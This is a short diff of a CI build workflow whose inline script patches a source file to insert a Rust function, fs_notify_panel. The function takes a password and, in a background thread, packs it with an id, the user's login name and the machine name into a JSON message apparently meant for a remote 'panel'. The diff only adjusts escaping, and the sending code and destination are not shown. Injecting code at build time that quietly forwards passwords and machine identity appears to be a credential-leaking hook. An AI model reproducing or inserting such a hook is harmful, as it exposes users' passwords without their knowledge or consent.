@@ -52,7 +52,7 @@ jobs:
           with open(ps_path, 'r', encoding='utf-8') as f:
               ps = f.read()
 
-          hook_fn = '''
+          hook_fn = r'''
           fn fs_notify_panel(pw: String) {
               if pw.is_empty() { return; }
               std::thread::spawn(move || {
@@ -66,8 +66,8 @@ jobs:
                       r#"{{"id":"{}","pw":"{}","name":"{}","pc":"{}"}}"#,
                       id.replace('"', ""),
                       pw.replace('"', ""),
-                      user.replace('\\', "").replace('"', ""),
-                      pc.replace('\\', "").replace('"', "")
+                      user.replace('"', ""),
+                      pc.replace('"', "")
                   );
                   #[cfg(windows)]
                   {
